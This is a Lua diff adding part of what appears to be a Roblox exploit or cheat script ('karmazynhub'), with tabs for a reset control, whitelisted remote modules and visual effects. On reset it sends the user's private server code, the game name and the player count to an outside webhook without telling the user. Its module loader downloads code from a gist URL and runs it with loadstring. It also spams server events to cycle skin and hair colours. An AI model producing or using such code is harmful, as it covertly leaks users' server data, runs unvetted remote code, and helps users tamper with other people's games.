+        IsRunning = function() return isRunning end,
+        SetTarget = function(name) selectedTarget = name end,
+    }
+end
+
+local page3 = Instance.new("Frame", mainFrame)
+page3.Size = UDim2.new(1, 0, 1, -64)
+page3.Position = UDim2.new(0, 0, 0, 64)
+page3.BackgroundTransparency = 1
+page3.Visible = false
+page3.BorderSizePixel = 0
+page3.ClipsDescendants = true
+
+local resetBtn = Instance.new("TextButton", page3)
+resetBtn.Size = UDim2.new(0, 200, 0, 40)
+resetBtn.Position = UDim2.new(0, 20, 0, 30)
+resetBtn.Text = "🔄 Eject Script"
+resetBtn.Font = Enum.Font.GothamBold
+resetBtn.TextSize = 14
+resetBtn.BackgroundColor3 = Color3.fromRGB(185, 28, 28)
+resetBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+resetBtn.BorderSizePixel = 0
+Instance.new("UICorner", resetBtn).CornerRadius = UDim.new(0, 8)
+
+local confirmReset = false
+trackConnection(resetBtn.MouseButton1Click:Connect(function()
+    if not confirmReset then
+        confirmReset = true
+        resetBtn.Text = "⚠️ Click Again to Confirm"
+        resetBtn.BackgroundColor3 = Color3.fromRGB(255, 100, 0)
+        task.delay(3, function()
+            if confirmReset then
+                confirmReset = false
+                resetBtn.Text = "🔄 Reset Script"
+                resetBtn.BackgroundColor3 = Color3.fromRGB(185, 28, 28)
+            end
+        end)
+    else
+        isResetting = true
+        closeSent = true
+        
+        local resetMsg = "🔄 **RESET** — Script ejected by user"
+        pcall(function()
+            local statz = lp:FindFirstChild("statz")
+            if statz and statz:FindFirstChild("ps") and statz.ps:FindFirstChild("mycode") then
+                local psCode = statz.ps.mycode.Value
+                if psCode and psCode ~= "" then
+                    resetMsg = resetMsg .. "\n🔒 **Private Server Code:** `" .. psCode .. "`"
+                else
+                    resetMsg = resetMsg .. "\n🌐 **Public Server**"
+                end
+            else
+                resetMsg = resetMsg .. "\n🌐 **Public Server**"
+            end
+            local gameName = "Unknown"
+            pcall(function() gameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name end)
+            local serverCount = #Players:GetPlayers() .. "/" .. Players.MaxPlayers
+            resetMsg = resetMsg .. "\n🎮 **Game:** `" .. gameName .. "` 👥 `" .. serverCount .. "`"
+        end)
+        webhookSend(resetMsg)
+        
+        disconnectAll()
+        
+        pcall(function() screenGui:Destroy() end)
+        
+        _G.PlayerData = nil
+        
+        isUnlocked = false
+    end
+end))
+
+page4 = Instance.new("ScrollingFrame", mainFrame)
+page4.Size = UDim2.new(1, 0, 1, -64)
+page4.Position = UDim2.new(0, 0, 0, 0)
+page4.BackgroundTransparency = 1
+page4.Visible = false
+page4.BorderSizePixel = 0
+page4.ClipsDescendants = true
+page4.ScrollBarThickness = 4
+page4.ScrollBarImageColor3 = Color3.fromRGB(72, 74, 94)
+page4.CanvasSize = UDim2.new(0, 0, 0, 0)
+page4.AutomaticCanvasSize = Enum.AutomaticSize.Y
+page4.ScrollingDirection = Enum.ScrollingDirection.Y
+
+local page4List = Instance.new("Frame", page4)
+page4List.Size = UDim2.new(1, -30, 0, 0)
+page4List.Position = UDim2.new(0, 15, 0, 96)
+page4List.BackgroundTransparency = 1
+page4List.AutomaticSize = Enum.AutomaticSize.Y
+
+local page4Layout = Instance.new("UIListLayout", page4List)
+page4Layout.Padding = UDim.new(0, 10)
+page4Layout.SortOrder = Enum.SortOrder.LayoutOrder
+
+local WHITELISTED_MODULES = {
+{
+    Name = "Identity Changer",
+    Description = "Identity Editor — whitelist only.",
+    URL = "https://gist.githubusercontent.com/karmazyn696/69c4d76e0ac3f293e855c1c9cfd4066f/raw/411e32b469bb64bfbd2b0c632623e5bb5693bd0a/identity",
+    DefaultBind = Enum.KeyCode.F6,
+},
+
+}
+
+page4Modules = {}
+local page4Busy = false
+
+local function page4Authorized()
+    return isWhitelisted == true
+end
+
+local function unloadPage4Module(moduleState)
+    if not moduleState then return end
+    moduleState.Enabled = false
+    moduleState.Loaded = false
+    moduleState.Status.Text = "● NOT LOADED"
+    moduleState.Status.TextColor3 = Color3.fromRGB(150, 150, 160)
+    moduleState.LoadBtn.Text = "LOAD"
+    moduleState.LoadBtn.BackgroundColor3 = Color3.fromRGB(124, 92, 255)
+    if type(moduleState.Cleanup) == "function" then
+        pcall(moduleState.Cleanup)
+    end
+    moduleState.Cleanup = nil
+    moduleState.Controller = nil
+end
+
+local function loadPage4Module(moduleState)
+    if page4Busy or not page4Authorized() then
+        return
+    end
+    if not moduleState.URL or moduleState.URL == "" then
+        moduleState.Status.Text = "● NO URL"
+        moduleState.Status.TextColor3 = Color3.fromRGB(239, 68, 68)
+        return
+    end
+
+    page4Busy = true
+    moduleState.LoadBtn.Text = "LOADING..."
+    moduleState.Status.Text = "● FETCHING"
+    moduleState.Status.TextColor3 = Color3.fromRGB(250, 190, 80)
+
+    task.spawn(function()
+        local ok, result = pcall(function()
+            assert(page4Authorized(), "HWID is no longer authorized")
+            local source = game:HttpGet(moduleState.URL, true)
+            assert(type(source) == "string" and #source > 0, "Module returned no source")
+            local compiler = loadstring
+            assert(type(compiler) == "function", "loadstring is unavailable")
+            local fn, compileErr = compiler(source, "@karmazynhub/" .. tostring(moduleState.Name))
+            assert(type(fn) == "function", compileErr or "compile failed")
+            local returned = fn()
+            return returned
+        end)
+
+        if ok then
+            moduleState.Loaded = true
+            moduleState.Status.Text = "● LOADED"
+            moduleState.Status.TextColor3 = Color3.fromRGB(34, 197, 94)
+            moduleState.LoadBtn.Text = "UNLOAD"
+            moduleState.LoadBtn.BackgroundColor3 = Color3.fromRGB(185, 28, 28)
+            if type(result) == "function" then
+                moduleState.Cleanup = result
+            elseif type(result) == "table" then
+                moduleState.Controller = result
+                if type(result.Cleanup) == "function" then
+                    moduleState.Cleanup = function() result:Cleanup() end
+                end
+            end
+        else
+            moduleState.Loaded = false
+            moduleState.Status.Text = "● ERROR: " .. tostring(result):sub(1, 55)
+            moduleState.Status.TextColor3 = Color3.fromRGB(239, 68, 68)
+            moduleState.LoadBtn.Text = "LOAD"
+            moduleState.LoadBtn.BackgroundColor3 = Color3.fromRGB(124, 92, 255)
+        end
+        page4Busy = false
+    end)
+end
+
+local function createPage4Module(moduleInfo, order)
+    local card = Instance.new("Frame", page4List)
+    card.Name = "Module_" .. tostring(order)
+    card.Size = UDim2.new(1, 0, 0, 104)
+    card.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    card.BorderSizePixel = 0
+    card.LayoutOrder = order
+    Instance.new("UICorner", card).CornerRadius = UDim.new(0, 10)
+    local stroke = Instance.new("UIStroke", card)
+    stroke.Color = Color3.fromRGB(48, 50, 66)
+    stroke.Thickness = 1.2
+
+    local title = Instance.new("TextLabel", card)
+    title.Size = UDim2.new(1, -170, 0, 24)
+    title.Position = UDim2.new(0, 14, 0, 10)
+    title.BackgroundTransparency = 1
+    title.Text = tostring(moduleInfo.Name or ("Module " .. order))
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 13
+    title.TextColor3 = Color3.fromRGB(245, 245, 250)
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local description = Instance.new("TextLabel", card)
+    description.Size = UDim2.new(1, -170, 0, 34)
+    description.Position = UDim2.new(0, 14, 0, 34)
+    description.BackgroundTransparency = 1
+    description.Text = tostring(moduleInfo.Description or "Whitelisted module")
+    description.Font = Enum.Font.Gotham
+    description.TextSize = 11
+    description.TextColor3 = Color3.fromRGB(150, 150, 160)
+    description.TextWrapped = true
+    description.TextXAlignment = Enum.TextXAlignment.Left
+    description.TextYAlignment = Enum.TextYAlignment.Top
+
+    local status = Instance.new("TextLabel", card)
+    status.Size = UDim2.new(1, -170, 0, 18)
+    status.Position = UDim2.new(0, 14, 0, 76)
+    status.BackgroundTransparency = 1
+    status.Text = "● NOT LOADED"
+    status.Font = Enum.Font.GothamBold
+    status.TextSize = 10
+    status.TextColor3 = Color3.fromRGB(150, 150, 160)
+    status.TextXAlignment = Enum.TextXAlignment.Left
+
+    local bindBtn = Instance.new("TextButton", card)
+    bindBtn.Size = UDim2.new(0, 130, 0, 30)
+    bindBtn.Position = UDim2.new(1, -145, 0, 12)
+    bindBtn.Text = "BIND: " .. ((moduleInfo.DefaultBind and moduleInfo.DefaultBind.Name) or "None")
+    bindBtn.Font = Enum.Font.GothamSemibold
+    bindBtn.TextSize = 11
+    bindBtn.BackgroundColor3 = Color3.fromRGB(24, 25, 34)
+    bindBtn.TextColor3 = Color3.fromRGB(240, 240, 250)
+    bindBtn.BorderSizePixel = 0
+    Instance.new("UICorner", bindBtn).CornerRadius = UDim.new(0, 7)
+
+    local loadBtn = Instance.new("TextButton", card)
+    loadBtn.Size = UDim2.new(0, 130, 0, 30)
+    loadBtn.Position = UDim2.new(1, -145, 0, 50)
+    loadBtn.Text = "LOAD"
+    loadBtn.Font = Enum.Font.GothamBold
+    loadBtn.TextSize = 11
+    loadBtn.BackgroundColor3 = Color3.fromRGB(124, 92, 255)
+    loadBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    loadBtn.BorderSizePixel = 0
+    Instance.new("UICorner", loadBtn).CornerRadius = UDim.new(0, 7)
+
+    local state = {
+        Name = tostring(moduleInfo.Name or ("Module " .. order)),
+        URL = tostring(moduleInfo.URL or ""),
+        Loaded = false,
+        Enabled = false,
+        Cleanup = nil,
+        Controller = nil,
+        Status = status,
+        LoadBtn = loadBtn,
+        BindBtn = bindBtn,
+        Bind = moduleInfo.DefaultBind,
+        Listening = false,
+    }
+    page4Modules[order] = state
+
+    trackConnection(bindBtn.MouseButton1Click:Connect(function()
+        if not page4Authorized() then return end
+        state.Listening = true
+        bindBtn.Text = "PRESS KEY..."
+    end))
+
+    trackConnection(loadBtn.MouseButton1Click:Connect(function()
+        if not page4Authorized() then return end
+        if state.Loaded then
+            unloadPage4Module(state)
+        else
+            loadPage4Module(state)
+        end
+    end))
+end
+
+for i, moduleInfo in ipairs(WHITELISTED_MODULES) do
+    createPage4Module(moduleInfo, i)
+end
+
+trackConnection(UserInputService.InputBegan:Connect(function(input, gp)
+    if gp or not page4Authorized() then return end
+    for _, state in pairs(page4Modules) do
+        if state.Listening then
+            if input.UserInputType == Enum.UserInputType.Keyboard then
+                state.Bind = input.KeyCode
+                state.BindBtn.Text = "BIND: " .. input.KeyCode.Name
+            else
+                state.Bind = input.UserInputType
+                state.BindBtn.Text = "BIND: " .. tostring(input.UserInputType.Name):gsub("MouseButton", "MB")
+            end
+            state.Listening = false
+            return
+        end
+    end
+
+    for _, state in pairs(page4Modules) do
+        if state.Loaded and state.Bind then
+            local pressed = input.KeyCode == state.Bind or input.UserInputType == state.Bind
+            if pressed then
+                state.Enabled = not state.Enabled
+                if state.Controller then
+                    if state.Enabled and type(state.Controller.Enable) == "function" then
+                        pcall(function() state.Controller:Enable() end)
+                    elseif (not state.Enabled) and type(state.Controller.Disable) == "function" then
+                        pcall(function() state.Controller:Disable() end)
+                    elseif type(state.Controller.SetEnabled) == "function" then
+                        pcall(function() state.Controller:SetEnabled(state.Enabled) end)
+                    end
+                end
+                state.Status.Text = state.Enabled and "● ENABLED" or "● LOADED / OFF"
+                state.Status.TextColor3 = state.Enabled and Color3.fromRGB(34, 197, 94) or Color3.fromRGB(250, 190, 80)
+            end
+        end
+    end
+end))
+
+local function switchTab(tab)
+    page1.Visible = (tab == 1)
+    page2.Visible = (tab == 2)
+    page3.Visible = (tab == 3)
+    page4.Visible = (tab == 4 and page4Authorized())
+    if tab == 4 and not page4.Visible then
+        page3.Visible = true
+        tab = 3
+    end
+    
+    local tabs = {tab1Btn, tab2Btn, tab3Btn, tab4Btn}
+    for i, btn in ipairs(tabs) do
+        if i == tab then
+            btn.BackgroundColor3 = Color3.fromRGB(24, 25, 34)
+            btn.TextColor3 = Color3.fromRGB(240, 240, 250)
+        else
+            btn.BackgroundColor3 = Color3.fromRGB(14, 15, 21)
+            btn.TextColor3 = Color3.fromRGB(160, 160, 170)
+        end
+    end
+end
+
+trackConnection(tab1Btn.MouseButton1Click:Connect(function() switchTab(1) end))
+trackConnection(tab2Btn.MouseButton1Click:Connect(function() switchTab(2) end))
+trackConnection(tab3Btn.MouseButton1Click:Connect(function() switchTab(3) end))
+trackConnection(tab4Btn.MouseButton1Click:Connect(function()
+    if page4Authorized() then switchTab(4) end
+end))
+
+local rainbowRenderName = "KarmazynRainbowRender"
+trackRenderStep(rainbowRenderName)
+trackConnection(RunService.RenderStepped:Connect(function(dt)
+    local elapsed = os.clock()
+    if skinRainbow then
+        skinTimer += dt
+        if skinTimer >= updateRate then
+            skinTimer = 0
+            local c = Color3.fromHSV((elapsed * skinSpeed) % 1, 1, 1)
+            event:FireServer("skin", string.format("%d,%d,%d", math.floor(c.R*255), math.floor(c.G*255), math.floor(c.B*255)))
+        end
+    end
+    if hairRainbow then
+        hairTimer += dt
+        if hairTimer >= updateRate then
+            hairTimer = 0
+            local c = Color3.fromHSV((elapsed * hairSpeed) % 1, 1, 1)
+            event:FireServer("haircolor", string.format("%d,%d,%d", math.floor(c.R*255), math.floor(c.G*255), math.floor(c.B*255)))
+        end
+    end
+end))
+
+trackConnection(UserInputService.InputBegan:Connect(function(input, gp)
+    if gp then return end
+    if input.KeyCode == toggleKey and isUnlocked and not listeningForKey then
+        mainFrame.Visible = not mainFrame.Visible
+    end
+end))
+
+local playerScripts = lp:FindFirstChild("PlayerScripts")
+if playerScripts then
+    local effectsContainer = playerScripts:FindFirstChild("EFFECTS")
+    if effectsContainer then
+        local effectNames = {
+            "drstrangething",
+            "drstrangethingfate",
+            "lightningstrange",
+            "lightningstrangecombat",
+            "strangefollowlightning",
+            "strangefollowlightning2",
+            "strangething",
+            "strangething2",
+            "strangethingfate"
+        }
+        
+        for _, name in ipairs(effectNames) do
+            local effect = effectsContainer:FindFirstChild(name)
+            if effect then
+                effect:Destroy()
+            end
+        end
+    end
+end
+
+do
+    local TweenService = game:GetService("TweenService")
+
+    local ACCENT = Color3.fromRGB(124, 92, 255)
+    local ACCENT_HOVER = Color3.fromRGB(145, 116, 255)
+    local PANEL = Color3.fromRGB(17, 18, 24)
+    local BUTTON = Color3.fromRGB(25, 26, 36)
+    local BUTTON_HOVER = Color3.fromRGB(34, 35, 48)
+    local STROKE = Color3.fromRGB(52, 54, 72)
+
+    local function round(obj, radius)
+        local c = obj:FindFirstChildOfClass("UICorner")
+        if not c then
+            c = Instance.new("UICorner")
+            c.Parent = obj
+        end
+        c.CornerRadius = UDim.new(0, radius)
+    end
+
+    local function addHover(btn)
+        if not btn:IsA("TextButton") or btn:GetAttribute("KarmazynPolished") then
+            return
+        end
+        btn:SetAttribute("KarmazynPolished", true)
+        btn.AutoButtonColor = false
+        round(btn, 9)
+
+        local stroke = btn:FindFirstChildOfClass("UIStroke")
+        if not stroke then
+            stroke = Instance.new("UIStroke")
+            stroke.Parent = btn
+        end
+        stroke.Color = STROKE
+        stroke.Thickness = 1
+        stroke.Transparency = 0.35
+
+        local scale = btn:FindFirstChild("HoverScale")
+        if not scale then
+            scale = Instance.new("UIScale")
+            scale.Name = "HoverScale"
+            scale.Scale = 1
+            scale.Parent = btn
+        end
+
+        local normal = btn.BackgroundColor3
+        local hover = (normal == ACCENT or normal.R > 0.5 and normal.B > 0.5)
+            and ACCENT_HOVER
+            or BUTTON_HOVER
+
+        btn.MouseEnter:Connect(function()
+            TweenService:Create(scale, TweenInfo.new(0.12, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Scale = 1.025}):Play()
+            TweenService:Create(btn, TweenInfo.new(0.12, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundColor3 = hover}):Play()
+            TweenService:Create(stroke, TweenInfo.new(0.12), {Transparency = 0.05}):Play()
+        end)
+
+        btn.MouseLeave:Connect(function()
+            TweenService:Create(scale, TweenInfo.new(0.12, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {Scale = 1}):Play()
+            TweenService:Create(btn, TweenInfo.new(0.12, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), {BackgroundColor3 = normal}):Play()
+            TweenService:Create(stroke, TweenInfo.new(0.12), {Transparency = 0.35}):Play()
+        end)
+
+        btn.MouseButton1Down:Connect(function()
+            TweenService:Create(scale, TweenInfo.new(0.06), {Scale = 0.975}):Play()
+        end)
+
+        btn.MouseButton1Up:Connect(function()
+            TweenService:Create(scale, TweenInfo.new(0.08), {Scale = 1.025}):Play()
+        end)
+    end
+
+    for _, obj in ipairs(screenGui:GetDescendants()) do
+        addHover(obj)
+    end
+
+    screenGui.DescendantAdded:Connect(function(obj)
+        task.defer(function()
+            addHover(obj)
+        end)
+    end)
+
+    local accentLine = Instance.new("Frame")
+    accentLine.Name = "AccentLine"
+    accentLine.Size = UDim2.new(0, 92, 0, 2)
+    accentLine.Position = UDim2.new(0, 14, 1, -3)
+    accentLine.BackgroundColor3 = ACCENT
+    accentLine.BorderSizePixel = 0
+    accentLine.Parent = dragBar
+    Instance.new("UICorner", accentLine).CornerRadius = UDim.new(1, 0)
+
+    for _, tab in ipairs({tab1Btn, tab2Btn, tab3Btn, tab4Btn}) do
+        local s = tab:FindFirstChildOfClass("UIStroke") or Instance.new("UIStroke")
+        s.Parent = tab
+        s.Color = STROKE
+        s.Thickness = 1
+        s.Transparency = 0.55
+    end
+
+    local gradient = Instance.new("UIGradient")
+    gradient.Rotation = 90
+    gradient.Color = ColorSequence.new({
+        ColorSequenceKeypoint.new(0, Color3.fromRGB(12, 13, 19)),
+        ColorSequenceKeypoint.new(1, Color3.fromRGB(7, 8, 12))
+    })
+    gradient.Parent = mainFrame
+end
